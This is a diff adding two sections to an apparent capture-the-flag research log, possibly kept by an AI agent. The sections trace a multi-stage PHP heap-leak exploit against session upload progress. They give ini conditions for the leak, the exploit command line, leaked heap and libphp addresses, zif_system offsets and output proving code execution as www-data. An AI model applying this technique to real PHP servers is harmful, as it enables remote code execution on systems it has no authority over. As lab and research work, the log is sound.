@@ -4169,3 +4169,124 @@ Results: container (off mode) `200 / 3649 B / cookie=0`; instance `200 / 3750 B 
 | same on the container | L = 39, 98, 103, 231 × `-bhdr` 1, 2 |
 | `-aulen` (progress value length) | 3, 8, 32, 40, 98, 127, 231, 400 |
 | `-pslen` (POST `PHPSESSID` length) × `-border` | 1, 8, 32, 40, 98, 103, 127, 231 × 0, 1 (`pslen=98 border=1` reset the worker once) |
+
+## 132. `display_errors = On` is what makes the PoC's stage-1 pair leak, and the off-mode
+### world only has two states
+
+The container is the fast oracle (same PHP 8.5.11, same ini family as the instance, one
+request round trip in milliseconds instead of ~15 s over the TLS bridge to the instance), so
+the PoC's stage-1 pair was run against it while the instance sweep ran in parallel.
+
+**The decisive ini knob is `display_errors`, not `session.auto_start`.** Matrix, PoC shape
+(`bin/dgwspoc`, official profile: 1001 `p%04d` fields, `PHPSESSID="\x00"`, progress `"pwn"`,
+file part `f`/`a.txt`/64×A, one `big` field, 841 numeric fillers, forged field `1999`):
+
+| ini | result |
+| --- | --- |
+| `display_errors = On`, `session.auto_start = 1` | `cookie=11468 decoded=7782` — **the leak** |
+| `display_errors = Off`, `session.auto_start = 1` | `cookie=32` |
+| `display_errors = Off`, `session.auto_start = 0` | `cookie=32` at `-huge-mb 1`, `cookie=0` at `-huge-mb >= 2` |
+| `display_errors = On`, `session.auto_start = 0` | `cookie=11468 decoded=7782` — **the leak** |
+| `display_errors = Off`, `auto_start = 0`, `output_buffering = 4096` | `cookie=0` |
+
+The 7782-byte leak is saved in `tmp/pn/leakon.resp` (15859-byte raw response). Its decoded
+body is the expected stage-1 payload: runs of heap bytes with repeating `0x7F…` pointers
+every 64 bytes, plus `'L'`/`'A'` filler residue from our own request, which is what the
+allocator reuses for `PS(id)`. `chunk_base_from_cookie`-style grouping was not yet run
+against it; that is the next thing to do on the container, which now leaks on demand.
+
+The On response also carries four PHP warnings, which pin down what the request does:
+
+```
+PHP Request Startup: Failed to read session data: files (path: /tmp)
+PHP Request Startup: Failed to write session data (files). ... session.save_path ... (/tmp)
+PHP Request Startup: Session cookie cannot be sent after headers have already been sent
+PHP Request Startup: Session ID is too long or contains illegal characters. Only the
+  A-Z, a-z, 0-9, '-', and ',' characters are allowed
+```
+
+The last one comes from A's `PHPSESSID = "\x00"` field, and the pair of read/write warnings
+is the `files` handler path that allocates the long string the id later reuses. The working
+theory: with `display_errors On` the request output layer keeps long strings alive until
+end of request, so the chunk the id lands on at the *next* request carries a long `len`
+field; with errors Off the id reuses either the previous 32-char id or the empty POST
+`PHPSESSID` copy, which is exactly the two states we see.
+
+Two sweeps were launched against the live instance (`...-8c26bda6ba880cb3`, bridged to
+`127.0.0.1:8444`) with the same shape: `stage1_n` 820..860 step 1 at `-huge-mb 12`, and
+820..1500 step 6 at `-huge-mb 1` (the smaller huge field cuts a round trip to a few
+seconds). Both only print values where the decoded cookie length is not 32. At the time of
+writing, 820..860 has produced `decoded=32` for every value tried so far.
+
+The instance page emits no notices, so its `display_errors` is Off, and neither
+`display_errors` nor `output_buffering` can be set per request under
+`PHP_SESSION_UPLOAD_PROGRESS`. So the stage-1 question is which request shape puts a long
+zend_string under the id chunk while errors are Off.
+
+`bin/dgwspoc` gained `-hex` (print the cookie bytes as hex, which distinguishes a generated
+hex id such as `c4fbd097d802d12ed97f9e831457dc1b` from reused heap bytes) and `-bcount N`
+(one A followed by N Bs, to walk the heap state forward without re-warming). `-bcount 12`
+at `-huge-mb` 1 and 12 stayed inside {0, 32}, as did a 42-point grid of `-huge-mb` {1,3,5,
+7,9,12} × `-stage1-n` {835,837,…,847}. Repeating the whole run with a fixed `-sid` also
+stayed flat, so the session file read buffer is not the source of the long string.
+
+Container ini state after this stretch: `display_errors = Off`, `session.auto_start = 0`,
+`output_buffering = 4096` (the last only to test the buffering theory). `docker/php.ini.bak-off`
+still holds the plain Off/Off variant.
+
+## 133. The PoC runs end to end on the container, so stage 1 on the instance is the only gap
+
+`python3 exploit.py -u http://127.0.0.1:8088/live.php --offsets-file out/offsets.env
+--retries 4 --no-pre-rotate --no-retry-rotate` with `P2S_DUMP` set gave full code execution
+in the lab container on the first stage-1 attempt:
+
+```
+[*] stage 1: heap leak (attempt 1/4)
+[+] chunk base = 0x7f7af4200000
+[*] stage 2: libphp leak (attempt 1/4)
+[+] libphp base = 0x7f7af0c00000
+[*] stage 3: HTDATA=0x7f7af42690d8 ZIF=0x7f7af11996e0
+[+] W3 attempt 1
+PROOF: uid=33(www-data) gid=33(www-data) groups=33(www-data)
+```
+
+The offsets came from the container's own `libphp.so` (`zif_system 0x5996e0`,
+`zval_ptr_dtor 0x7b47a0`), written to `out/offsets.env`, with `htdata = 0x690d8`. Those are
+the same numbers the instance's `work/libphp.so` (PHP 8.5.11) should use, so stage 2 and 3
+need no further work once stage 1 lands.
+
+Two things matter for reproducing that state:
+
+1. The PoC's own worker rotation is not required — `--no-pre-rotate --no-retry-rotate` works.
+2. The leaking state needs `display_errors = On`. `session.auto_start` and
+   `session.use_only_cookies` do not matter on their own: with errors On the pair
+   (auto_start 0/1) × (use_only_cookies 0/1) gave `0, 0, 32, 32`.
+
+The 7782-byte leak was then captured twice, and the same shape later fell back to `32` and
+`0` after the sibling chat's lab work swapped `docker/www/live.php` between the 3431-byte
+trimmed page and a ~15.4 KB page. Response size tracks the page: `3649`/`3823` bytes for the
+3431-byte page, `15850` for the padded one. A padded 12 KB comment reproduces the response
+size but not the leak, so page *content* also matters; the original 15.4 KB page is not
+saved in `tmp/pn/` (`base.html` is the 3431-byte version).
+
+With errors Off (the instance's config) an ini scan produced only the same two length
+classes. Baseline `0`; `memory_limit = 32M` moved it to `32`; `session.upload_progress.cleanup
+= Off`, `session.use_strict_mode = 1`, `output_buffering = 4096`, `session.serialize_handler
+= json`, `max_input_vars = 5000`, `session.use_only_cookies = 0` and the cleanup+strict pair
+all stayed `0`. A 42-point grid of `-huge-mb` × `-stage1-n` and an 18-point grid of
+`-ncookies` × `-cookielen` stayed inside {0, 32}.
+
+Request-side knobs that did nothing for the length: `-forge-len` {0x40, 0x100, 0x400, 0x1000,
+0x4000} × `-forge-off` {0, 16} — the reply length does not track the forged length word, so
+the forged field only matters from stage 2 onwards. Trans-sid rewriting is absent from the
+body on both target and container (`use_only_cookies = 1`), so the cookie is the only channel.
+
+Instance status: `./bin/ctf instance 26 terminate` then `create` returned the same flight
+host with a fresh `expires_at` of `2026-12-03T15:01:38Z`, so the bridge on `127.0.0.1:8444`
+kept working and the worker is cold. Request A on the instance contains no PHP warnings
+(3686 bytes = headers + the 3431-byte page), which confirms `display_errors Off`. Observed
+length classes on the instance: `32` (PoC shape, `-huge-mb 12`, `stage1_n` 820..860), `0`
+(`-huge-mb 1`, `stage1_n` >= 964) and `98` for the classic single-request shape.
+
+`bin/dgwspoc` gained `-hex`, `-bcount`, `-dumpA` (write A's response, which is how the
+warning check was done) and `-ncookies`/`-cookielen`.
